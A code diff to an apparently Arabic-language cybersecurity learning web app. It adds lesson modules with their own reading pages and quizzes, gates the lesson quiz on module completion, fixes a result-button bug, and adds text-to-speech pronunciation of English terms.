+const modsDone=s=>!s.mods||s.mods.every(modDone);
+const quizOpen=s=>lessonOpen(s)&&(lessonDone(s)||modsDone(s));
 function lessonOpen(s){const l=s.level;if(!levelOpen(l))return false;if(P.skip[l.id]||(P.exam[l.id]||0)>=PASS)return true;const i=l.lessons.indexOf(s);return i===0||lessonDone(l.lessons[i-1])}
 function examOpen(l){return levelOpen(l)}
 function levelStats(l){const done=l.lessons.filter(lessonDone).length;const ex=(P.exam[l.id]||0)>=PASS;const total=l.lessons.length+1;return {done,ex,total,pct:Math.round((done+(ex?1:0))/total*100)}}
@@ -1809,7 +2534,8 @@ function lesson(id){const s=LESSONS[id];if(!s)return home();if(!lessonOpen(s)){t
 <\/div>
  ${s.note?`<p class="note">${ti('info',20,2)} ${s.note}<\/p>`:''}
 `;
- if(READ[id])h+=`<a class="readcard ${P.read[id]?'done':''}" href="#read-${id}">${ti('book',34,2)}<div><h2>${P.read[id]?'راجع الدرس':'ابدأ الدرس'}<\/h2><p>${READ[id].length} صفحات قصيرة تشرح الحلقة من الصفر بالأمثلة والرسوم.${P.read[id]?' قرأته ✓':` +${XP.read} نقطة.`}<\/p><\/div><span class="btn pri">${P.read[id]?'افتح':'ابدأ'}<\/span><\/a>`;
+ if(READ[id])h+=`<a class="readcard ${P.read[id]?'done':''}" href="#read-${id}">${ti('book',34,2)}<div><h2>${s.mods?'نظرة عامة سريعة':P.read[id]?'راجع الدرس':'ابدأ الدرس'}<\/h2><p>${READ[id].length} صفحات ${s.mods?'تعطيك الصورة الكبيرة قبل الوحدات المفصلة.':'قصيرة تشرح الحلقة من الصفر بالأمثلة والرسوم.'}${P.read[id]?' قرأته ✓':` +${XP.read} نقطة.`}<\/p><\/div><span class="btn pri">${P.read[id]?'افتح':'ابدأ'}<\/span><\/a>`;
+ if(s.mods)h+=modsBlock(s);
  if(s.res.length)h+=sec('res','play','المصادر والفيديوهات',`${rd}/${s.res.length}`,`<p class="hint">علّم كل مصدر بعد إنهائه لتحصل على +${XP.res} نقاط.<\/p><ul class="res">${s.res.map(r=>{const yt=/youtube/.test(r.u);return `<li class="${P.res[r.u]?'done':''}"><span class="rk ${yt?'yt':''}">${ti(yt?'play':'globe',22,2)}<\/span><div><h3>${r.t}<\/h3><p>${r.d}<\/p><div class="row"><a class="btn sm ${yt?'yt':''}" href="${r.u}" target="_blank" rel="noopener">${yt?'مشاهدة على يوتيوب':'فتح المصدر'}<\/a><label class="chk"><input type="checkbox" data-res="${esc(r.u)}" ${P.res[r.u]?'checked':''}><span>أنهيته<\/span><\/label><span class="tag">${r.k}<\/span><\/div><\/div><\/li>`}).join('')}<\/ul>`,true);
  if(s.tools)h+=sec('tools','toolbox','الأدوات وأوامرها',s.tools.length,`<div class="grid">${s.tools.map(t=>`<div class="mini tool"><h3 dir="ltr">${esc(t.name)}<\/h3><p>${esc(t.desc)}<\/p><ul class="cmds">${t.cmds.map(c=>/[؀-ۿ]/.test(c)?`<li class="feat">${esc(c)}<\/li>`:`<li><code dir="ltr">${esc(c)}<\/code><button class="cp" data-cp="${esc(c)}">نسخ<\/button><\/li>`).join('')}<\/ul><a href="${esc(t.url)}" target="_blank" rel="noopener">الموقع الرسمي ↗<\/a><\/div>`).join('')}<\/div>`,true);
  if(s.concepts)h+=sec('con','bulb','المفاهيم الأساسية',s.concepts.length,`<dl class="concepts">${s.concepts.map(c=>`<div><dt>${c[0]}<\/dt><dd>${c[1]}<\/dd><\/div>`).join('')}<\/dl>`,false);
@@ -1821,14 +2547,22 @@ function lesson(id){const s=LESSONS[id];if(!s)return home();if(!lessonOpen(s)){t
  if(s.tips)h+=sec('tips','list','نصائح عملية',s.tips.length,`<ul class="tips">${s.tips.map(t=>`<li>${t}<\/li>`).join('')}<\/ul>`,false);
  if(s.labs)h+=s.labs.map(x=>`<a class="examcard labcard ${P.labs[x.id]?'done':''}" href="#lab-${x.id}">${ti('terminal',30,2)}<div><h2>مختبر: ${x.title}<\/h2><p>${x.steps.length} مهام تكتب فيها الأوامر بنفسك في طرفية محاكاة.${P.labs[x.id]?' أنهيته ✓':` +${XP.lab} نقطة.`}<\/p><\/div><span class="btn pri">${P.labs[x.id]?'أعد':'ابدأ'}<\/span><\/a>`).join('');
  h+=`<div class="card sumc" id="sum"><h2>${ti('bulb',22,2.2)} الخلاصة ببساطة<\/h2><p>${s.summary}<\/p><p class="hint">راجع الخلاصة ثم اختبر نفسك في الأسفل.<\/p><\/div>
- <div id="quiz" class="examcard ${lessonDone(s)?'done':''}">${ti('trophy',30,2)}<div><h2>اختبر نفسك<\/h2><p>${Math.min(QN,pool(s).length)} أسئلة تُختار عشوائياً من بنك فيه ${pool(s).length} سؤالاً، فكل محاولة مختلفة. 3 قلوب، و+${XP.right} نقاط لكل إجابة صحيحة جديدة.<\/p><\/div><a class="btn pri" href="#quiz-${id}">${q!=null?'أعد':'ابدأ'}<\/a><\/div>
+ <div id="quiz" class="examcard ${lessonDone(s)?'done':''}">${ti('trophy',30,2)}<div><h2>اختبر نفسك<\/h2><p>${Math.min(QN,pool(s).length)} أسئلة تُختار عشوائياً من بنك فيه ${pool(s).length} سؤالاً، فكل محاولة مختلفة. 3 قلوب، و+${XP.right} نقاط لكل إجابة صحيحة جديدة.<\/p><\/div><a class="btn pri" href="#quiz-${id}" data-lock="${quizOpen(s)?'':'1'}">${q!=null?'أعد':'ابدأ'}<\/a><\/div>${s.mods&&!quizOpen(s)?`<p class="hint center">${ti('padlock',16,2)} يفتح الاختبار بعد نجاحك في كل وحدات الحلقة (${s.mods.filter(modDone).length}/${s.mods.length}).<\/p>`:''}
  <div class="pager">${nx?`<a class="btn" href="#lesson-${nx.id}" data-lock="${lessonOpen(nx)?'':'1'}">التالي: ${nx.title} ←<\/a>`:`<a class="btn" href="#exam-${l.id}">الاختبار الشامل ←<\/a>`}<\/div><\/section>`;
  return h}
+
+function modsBlock(s){const n=s.mods.filter(modDone).length;
+ return `<div class="mods" id="mods"><div class="mhead"><h2>${ti('list',22,2.2)} مسار الحلقة بالتفصيل<\/h2><span class="mpct">${n}/${s.mods.length}<\/span><\/div>
+ <p class="hint">كل وحدة تقابل جزءاً من فيديوهات الحلقة وتزيد عليها: اقرأ صفحاتها (بالصور والرسوم) ثم انجح في اختبارها لتفتح الوحدة التالية. اضغط على أي مصطلح إنجليزي لتسمع نطقه.<\/p>
+ <ol class="modl">${s.mods.map(m=>{const op=modOpen(m),d=modDone(m),r=P.mread[m.key],sc=P.mod[m.key];
+ return `<li class="mod ${d?'done':op?'':'locked'}"><span class="mn">${d?ti('check',20,3):op?m.n+1:ti('padlock',16,2)}<\/span><div class="mb"><h3>${m.t}<\/h3><p>${m.sub||''}<\/p>${m.vids&&m.vids.length?`<div class="mv">${ti('play',14,2)} يقابلها في الفيديو: ${m.vids.map(v=>`<a href="${v[1]}" target="_blank" rel="noopener">${v[0]}<\/a>`).join('، ')}<\/div>`:''}
+ <div class="row"><a class="btn sm ${r?'':'pri'}" href="#mr-${m.key}" data-lock="${op?'':'1'}">${ti('book',16,2)} ${r?'راجع':'اقرأ'} · ${m.pages.length} صفحات<\/a><a class="btn sm ${r&&!d?'pri':''}" href="#mq-${m.key}" data-lock="${op?'':'1'}">${ti('trophy',16,2)} اختبار الوحدة${sc!=null?' · '+sc+'%':''}<\/a><\/div><\/div><\/li>`}).join('')}<\/ol><\/div>`}
 
 // ================= محرك الاختبارات =================
 let Q=null;
 function startQuiz(kind,id){let qs,title,backH,hearts=3;
- if(kind==='quiz'){const s=LESSONS[id];if(!s)return home();if(!lessonOpen(s)){toast('هذه الحلقة مقفلة');return home()}qs=shuffle(pool(s)).slice(0,QN);title=s.title;backH='#lesson-'+id}
+ if(kind==='quiz'){const s=LESSONS[id];if(!s)return home();if(!lessonOpen(s)){toast('هذه الحلقة مقفلة');return home()}if(!quizOpen(s)){toast('انجح في كل وحدات الحلقة أولاً');return lesson(id)}qs=shuffle(pool(s)).slice(0,QN);title=s.title;backH='#lesson-'+id}
+ else if(kind==='mq'){const m=MODMAP[id];if(!m)return home();if(!modOpen(m)){toast('أكمل الوحدة السابقة أولاً');return lesson(m.lesson.id)}qs=shuffle(modQs(m)).slice(0,MQN);title=m.t;backH='#lesson-'+m.lesson.id}
  else if(kind==='exam'){const l=LEVELS.find(x=>x.id===id);if(!l)return home();if(!examOpen(l)){toast('هذا المستوى مقفل');return home()}const ex=shuffle(l.exam.map((q,i)=>({q,key:'e:'+id+':'+i}))).slice(0,8);qs=[...ex,...shuffle(l.lessons.flatMap(pool)).slice(0,EN-ex.length)];title='الاختبار الشامل: '+l.title;backH='#level-'+id;hearts=5}
  else if(kind==='place'){qs=placementQs();title='اختبار تحديد المستوى';backH='#home';hearts=0}
  else if(kind==='srs'){const t=today();qs=Object.keys(P.srs).filter(k=>P.srs[k][1]<=t).sort((a,b)=>P.srs[a][1]-P.srs[b][1]).map(k=>({q:qByKey(k),key:k})).filter(x=>x.q).slice(0,12);title='المراجعة الذكية';backH='#review';hearts=0;if(!qs.length)return `<section class="onb">${mascot('happy',110)}<h1>لا توجد مراجعة مستحقة اليوم<\/h1><p class="lead">الأسئلة التي تجيب عليها تعود إليك هنا على فترات متباعدة (يوم، يومين، 4 أيام، أسبوع...) حتى تثبت في ذاكرتك.<\/p><a class="btn pri" href="#review">رجوع<\/a><\/section>`}
@@ -1844,7 +2578,7 @@ const today=()=>Math.floor((Date.now()-new Date().getTimezoneOffset()*6e4)/864e5
 const cleanIn=v=>v.trim().replace(/\s+/g,' ').replace(/^\$\s*/,'').toLowerCase();
 const rightText=x=>x.t==='in'?x.a[0]:x.t==='ord'?x.items.map((s,i)=>(i+1)+'. '+s).join('، '):x.opts.find(o=>o.ok).t;
 const TYPEL={tf:'صح أم خطأ؟',in:'اكتب الإجابة',ord:'رتّب الخطوات'};
-function qByKey(k){const [t,id,i]=k.split(':');if(t==='q')return LESSONS[id]?.quiz[i];if(t==='b')return LESSONS[id]?.bank?.[i];if(t==='e')return LEVELS.find(x=>x.id===id)?.exam[i]}
+function qByKey(k){const [t,id,i]=k.split(':');if(t==='m')return MODMAP[id]?.bank[i];if(t==='q')return LESSONS[id]?.quiz[i];if(t==='b')return LESSONS[id]?.bank?.[i];if(t==='e')return LEVELS.find(x=>x.id===id)?.exam[i]}
 function quizView(){const x=Q.qs[Q.i];const n=Q.qs.length;const a=Q.ans;const ok=a!=null&&a.ok;
  let body;if(x.t==='in')body=`<form class="qin" data-inform><input id="qin" dir="ltr" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="${esc(x.ph||'اكتب هنا')}" ${a!=null?`disabled value="${esc(a.v)}" class="${ok?'ok':'bad'}"`:''}>${a==null?'<button class="btn pri" type="submit">تحقق<\/button>':''}<\/form>`;
  else if(x.t==='ord')body=`<ol class="ordpick">${x.pick.map(j=>`<li class="${a!=null?(x.items[x.pick.indexOf(j)]===x.pool[j].s?'ok':'bad'):''}">${x.pool[j].s}<\/li>`).join('')||'<li class="ph">اضغط على العناصر بالترتيب الصحيح<\/li>'}<\/ol>${a==null?`<div class="chips">${x.pool.map((p,j)=>x.pick.includes(j)?'':`<button class="chip" data-ord="${j}">${p.s}<\/button>`).join('')}<\/div><div class="row center">${x.pick.length?'<button class="btn" data-ordclr>مسح<\/button>':''}${x.pick.length===x.items.length?'<button class="btn pri" data-ordok>تحقق<\/button>':''}<\/div>`:''}`;
@@ -1860,13 +2594,16 @@ function grade(r){const x=Q.qs[Q.i];Q.ans=r;Q.marks[Q.i]=r.ok;const rec=Q.kind!=
 function finish(){const n=Q.qs.length;if(Q.kind==='place')return placementResult();
  const out=Q.max&&Q.hearts<=0;const p=Math.round(Q.right/n*100);const pass=!out&&p>=PASS;let bonus=0;
  if(Q.kind==='quiz'){const was=lessonDone(LESSONS[Q.id]);P.quiz[Q.id]=Math.max(P.quiz[Q.id]||0,out?0:p);if(pass&&!was)bonus+=XP.quizPass}
+ if(Q.kind==='mq'){const was=(P.mod[Q.id]||0)>=PASS;P.mod[Q.id]=Math.max(P.mod[Q.id]||0,out?0:p);if(pass&&!was)bonus+=XP.quizPass}
  if(Q.kind==='exam'){const was=(P.exam[Q.id]||0)>=PASS;P.exam[Q.id]=Math.max(P.exam[Q.id]||0,out?0:p);if(pass&&!was)bonus+=XP.exam}
  if(Q.kind==='srs'&&!P.bonus['srs:'+dkey()]){P.bonus['srs:'+dkey()]=1;bonus+=15}
  if(pass&&p===100&&!P.bonus['100:'+Q.kind+Q.id]){P.bonus['100:'+Q.kind+Q.id]=1;bonus+=XP.perfect}
  P.hist.unshift({t:Q.title,p:out?0:p,d:dkey()});P.hist=P.hist.slice(0,30);save();if(bonus)addXP(bonus);checkBadges();
  if(pass){beep('win');if(Q.kind==='exam'||p===100)confetti();vib(40)}else beep('bad');
- let next='';if(pass&&Q.kind==='quiz'){const s=LESSONS[Q.id];const l=s.level;const nx=l.lessons[l.lessons.indexOf(s)+1];next=nx?`<a class="btn pri big" href="#lesson-${nx.id}">الحلقة التالية<\/a>`:`<a class="btn pri big" href="#exam-${l.id}">الاختبار الشامل<\/a>`}
- else if(pass&&Q.kind==='exam'){const i=LEVELS.findIndex(x=>x.id===Q.id);const nl=LEVELS[i+1];next=(CORE.some(l=>l.id===Q.id)?`<a class="btn big" href="#cert-${Q.id}">🎓 احصل على شهادتك<\/a>`:'')+nl?`<a class="btn pri big" href="#level-${nl.id}">افتح: ${nl.title}<\/a>`:`<a class="btn pri big" href="#home">الخريطة<\/a>`}
+ let next='';if(pass&&Q.kind==='mq'){const m=MODMAP[Q.id],s=m.lesson,nm=s.mods[m.n+1];next=nm?`<a class="btn pri big" href="#mr-${nm.key}">الوحدة التالية: ${nm.t}<\/a>`:`<a class="btn pri big" href="#quiz-${s.id}">اختبار الحلقة كاملة<\/a>`}
+ else if(!pass&&Q.kind==='mq')next=`<a class="btn big" href="#mr-${Q.id}">راجع صفحات الوحدة<\/a>`;
+ else if(pass&&Q.kind==='quiz'){const s=LESSONS[Q.id];const l=s.level;const nx=l.lessons[l.lessons.indexOf(s)+1];next=nx?`<a class="btn pri big" href="#lesson-${nx.id}">الحلقة التالية<\/a>`:`<a class="btn pri big" href="#exam-${l.id}">الاختبار الشامل<\/a>`}
+ else if(pass&&Q.kind==='exam'){const i=LEVELS.findIndex(x=>x.id===Q.id);const nl=LEVELS[i+1];next=(CORE.some(l=>l.id===Q.id)?`<a class="btn big" href="#cert-${Q.id}">🎓 احصل على شهادتك<\/a>`:'')+(nl?`<a class="btn pri big" href="#level-${nl.id}">افتح: ${nl.title}<\/a>`:`<a class="btn pri big" href="#home">الخريطة<\/a>`)}
  else if(Q.kind==='wrong')next=`<a class="btn pri big" href="#review">رجوع للمراجعة<\/a>`;
  const nb=newBadges.splice(0);
  return `<section class="onb result">${mascot(pass||Q.kind==='wrong'?'happy':'sad',130)}<h1>${out?'نفدت القلوب!':pass?(p===100?'علامة كاملة!':'نجحت!'):Q.kind==='wrong'?'انتهت المراجعة':'قريب جداً!'}<\/h1>
@@ -1920,11 +2657,12 @@ function play(){const lv=LEVELS.filter(l=>l.lessons.some(s=>s.labs));const ph=PH
 
 // ----- قارئ الدروس -----
 let RD=null;
-function readStart(id){const s=LESSONS[id];if(!s||!READ[id])return home();if(!lessonOpen(s)){toast('أكمل الحلقة السابقة أولاً');return home()}RD={id,i:0,ans:{}};return readView()}
-function readView(){const pg=READ[RD.id],n=pg.length,p=pg[RD.i],s=LESSONS[RD.id];const a=RD.ans[RD.i];
+function readStart(id){const s=LESSONS[id];if(!s||!READ[id])return home();if(!lessonOpen(s)){toast('أكمل الحلقة السابقة أولاً');return home()}RD={id,pages:READ[id],i:0,ans:{}};return readView()}
+function modRead(key){const m=MODMAP[key];if(!m)return home();if(!modOpen(m)){toast('أكمل الوحدة السابقة أولاً');return lesson(m.lesson.id)}RD={id:m.lesson.id,mod:key,pages:m.pages,i:0,ans:{}};return readView()}
+function readView(){const pg=RD.pages,n=pg.length,p=pg[RD.i],s=LESSONS[RD.id];const a=RD.ans[RD.i];const m=RD.mod&&MODMAP[RD.mod];
  const chk=p.q?`<div class="qcheck"><b>${ti('bulb',20,2.2)} تحقق سريع<\/b><p>${p.q[0]}<\/p><div class="opts">${p.q[1].map((o,i)=>`<button class="opt ${a!=null?(i===p.q[2]?'ok':a===i?'bad':'dim'):''}" data-rq="${i}" ${a!=null?'disabled':''}>${o}<\/button>`).join('')}<\/div>${a!=null?`<p class="hint">${a===p.q[2]?'صحيح! ':'ليست هذه. '}${p.q[3]}<\/p>`:''}<\/div>`:'';
  return `<section class="reader u-${s.level.id}"><div class="qbar"><a class="x" href="#lesson-${RD.id}" aria-label="خروج">✕<\/a>${bar(Math.round((RD.i+1)/n*100),'q')}<span class="qn">${RD.i+1}/${n}<\/span><\/div>
- <small class="qt">${s.title}<\/small><h1>${p.h}<\/h1><div class="prose rd">${p.b}<\/div>${chk}
+ <small class="qt">${m?`${s.title} · الوحدة ${m.n+1}: ${m.t}`:s.title}<\/small>${RD.i===0?'<p class="sayhint">🔊 اضغط على أي مصطلح إنجليزي لتسمع نطقه، واضغط مرة ثانية لنطق أبطأ.<\/p>':''}<h1>${p.h}<\/h1><div class="prose rd">${p.b}<\/div>${chk}
  <div class="rnav">${RD.i>0?'<button class="btn" data-rp="-1">→ السابق<\/button>':'<span><\/span>'}${RD.i<n-1?`<button class="btn pri" data-rp="1" ${p.q&&a==null?'disabled title="أجب عن سؤال التحقق أولاً"':''}>التالي ←<\/button>`:`<button class="btn pri" data-rdone ${p.q&&a==null?'disabled':''}>أنهيت الدرس<\/button>`}<\/div><\/section>`}
 
 // ----- الطرفية -----
@@ -2043,15 +2781,29 @@ function route(){const h=location.hash.slice(1)||'home';let html;
  else if(h.startsWith('ctf-'))html=ctfStart(h.slice(4));
  else if(h.startsWith('cert-'))html=certPage(h.slice(5));
  else if(h.startsWith('read-'))html=readStart(h.slice(5));
+ else if(h.startsWith('mr-'))html=modRead(h.slice(3));
+ else if(h.startsWith('mq-'))html=startQuiz('mq',h.slice(3));
  else if(h.startsWith('lab-'))html=labStart(h);
  else if(h==='phish')html=phishStart();
  else if(h==='pass')html=passLab();
  else if(h==='gloss')html=gloss();
  else if(h==='me')html=profile();
  else html=home();
- app.innerHTML=html;window.scrollTo(0,0);if(h.startsWith('cert-'))(document.fonts?document.fonts.ready:Promise.resolve()).then(drawCert);const inQ=/^(quiz|exam|place|wrong|srs|lab-|phish|read-)/.test(h)||!P.onboard;document.body.classList.toggle('focus',inQ);
+ app.innerHTML=html;window.scrollTo(0,0);if(h.startsWith('cert-'))(document.fonts?document.fonts.ready:Promise.resolve()).then(drawCert);const inQ=/^(quiz|exam|place|wrong|srs|lab-|phish|read-|mr-|mq-)/.test(h)||!P.onboard;document.body.classList.toggle('focus',inQ);
  document.querySelectorAll('.tabs a').forEach(a=>a.classList.toggle('on',a.dataset.k===(h==='review'||h==='wrong'?'review':h==='me'?'me':/^(play|pass|gloss|ctf)/.test(h)?'play':'home')));paintTop()}
 window.addEventListener('hashchange',route);
+
+// ----- نطق المصطلحات -----
+let lastSay={t:'',at:0};
+function say(t){const slow=lastSay.t===t&&Date.now()-lastSay.at<5000;lastSay={t,at:slow?0:Date.now()};const r=slow?.6:.95;
+ try{if(NB&&NB.speak){if(NB.canSpeak&&!NB.canSpeak()){toast('فعّل محرك تحويل النص إلى كلام (Google) في إعدادات الهاتف');return}NB.speak(t,r);return}}catch(e){}
+ if('speechSynthesis' in window){try{speechSynthesis.cancel();const u=new SpeechSynthesisUtterance(t);u.lang='en-US';u.rate=r;const vs=speechSynthesis.getVoices();const v=vs.find(v=>/^en[-_]US/i.test(v.lang))||vs.find(v=>/^en/i.test(v.lang));if(v)u.voice=v;speechSynthesis.speak(u)}catch(e){}return}
+ toast(NB?'حدّث تطبيق درع من رابط التحميل لتسمع النطق':'النطق غير مدعوم في هذا المتصفح')}
+const SAYRX=/[A-Za-z][A-Za-z0-9+#'’\-\/]*(?:\.[A-Za-z0-9]+)*(?:[ \-][A-Za-z][A-Za-z0-9+#'’\-\/]*(?:\.[A-Za-z0-9]+)*)*/g;
+function speakify(root){const w=document.createTreeWalker(root,NodeFilter.SHOW_TEXT,{acceptNode:n=>{const p=n.parentElement;if(!p||p.closest('code,pre,script,style,button,a,input,textarea,label,.say,.nosay,svg,canvas,.term,.qbar,.tabs,.top'))return 2;return /[A-Za-z]{2}/.test(n.data)?1:2}});const ns=[];while(w.nextNode())ns.push(w.currentNode);
+ for(const n of ns){const d=n.data,f=document.createDocumentFragment();let last=0;d.replace(SAYRX,(m,i)=>{if(!/[A-Za-z]{2}/.test(m))return m;f.append(d.slice(last,i));const sp=document.createElement('span');sp.className='say';sp.dataset.say=m;sp.textContent=m;f.append(sp);last=i+m.length;return m});if(last){f.append(d.slice(last));n.replaceWith(f)}}}
+let spk=0;new MutationObserver(()=>{if(spk)return;spk=1;try{speakify(app)}finally{spk=0}}).observe(app,{childList:true,subtree:true});
+app.addEventListener('click',e=>{const sy=e.target.closest('.say');if(sy){say(sy.dataset.say);sy.classList.add('playing');setTimeout(()=>sy.classList.remove('playing'),800);return}});
 
 app.addEventListener('click',e=>{const t=e.target.closest('button,a,[data-flip]');if(!t)return;
  if(t.dataset.lock==='1'){e.preventDefault();beep('bad');vib(60);toast('مقفل: أكمل الخطوة السابقة أو انجح في الاختبار الشامل للمستوى السابق');t.classList.add('shake');setTimeout(()=>t.classList.remove('shake'),400);return}
@@ -2062,8 +2814,9 @@ app.addEventListener('click',e=>{const t=e.target.closest('button,a,[data-flip]'
  if(t.dataset.ord!=null&&Q&&Q.ans==null){Q.qs[Q.i].pick.push(+t.dataset.ord);app.innerHTML=quizView();return}
  if(t.hasAttribute('data-ordclr')){Q.qs[Q.i].pick=[];app.innerHTML=quizView();return}
  if(t.hasAttribute('data-ordok')&&Q&&Q.ans==null){const x=Q.qs[Q.i];grade({ok:x.pick.every((j,k)=>x.pool[j].s===x.items[k])});return}
- if(t.dataset.rq!=null&&RD&&RD.ans[RD.i]==null){const p=READ[RD.id][RD.i];RD.ans[RD.i]=+t.dataset.rq;beep(+t.dataset.rq===p.q[2]?'ok':'bad');app.innerHTML=readView();return}
- if(t.dataset.rp&&RD){RD.i=Math.max(0,Math.min(READ[RD.id].length-1,RD.i+ +t.dataset.rp));app.innerHTML=readView();window.scrollTo(0,0);return}
+ if(t.dataset.rq!=null&&RD&&RD.ans[RD.i]==null){const p=RD.pages[RD.i];RD.ans[RD.i]=+t.dataset.rq;beep(+t.dataset.rq===p.q[2]?'ok':'bad');app.innerHTML=readView();return}
+ if(t.dataset.rp&&RD){RD.i=Math.max(0,Math.min(RD.pages.length-1,RD.i+ +t.dataset.rp));app.innerHTML=readView();window.scrollTo(0,0);return}
+ if(t.hasAttribute('data-rdone')&&RD&&RD.mod){const k=RD.mod;if(!P.mread[k]){P.mread[k]=1;addXP(XP.read);toast('+'+XP.read+' نقطة! الآن اختبار الوحدة')}save();checkBadges();beep('win');location.hash='#mq-'+k;return}
  if(t.hasAttribute('data-rdone')&&RD){const id=RD.id;if(!P.read[id]){P.read[id]=1;addXP(XP.read);toast('+'+XP.read+' نقطة! الآن اختبر نفسك')}save();checkBadges();beep('win');location.hash='#lesson-'+id;setTimeout(()=>document.getElementById('quiz')?.scrollIntoView({behavior:'smooth'}),250);return}
  if(t.hasAttribute('data-ctfh')&&CT){CT.h++;app.innerHTML=ctfView();return}
  if(t.dataset.dec){const o=$('#dout');if(o)o.textContent=decOp(t.dataset.dec,$('#din').value);return}
